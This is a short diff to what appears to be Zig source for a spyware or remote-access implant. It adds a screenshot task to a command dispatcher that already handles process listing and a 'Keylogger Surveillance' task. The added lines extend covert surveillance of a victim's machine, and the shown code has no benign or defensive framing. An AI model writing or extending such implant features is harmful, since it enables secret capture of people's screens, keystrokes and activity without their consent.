@@ -58,6 +58,11 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
                 dbg("Process listing failed: {any}", .{err});
             };
         },
+        .PEX_SCREENSHOT => {
+            root.core.spy.takeScreenshot() catch |err| {
+                dbg("Screen capture failed: {any}", .{err});
+            };
+        },
         .PEX_KEYLOG => {
             dbg("Starting Keylogger Surveillance...", .{});
             // Parse duration from args (simplistic parse)
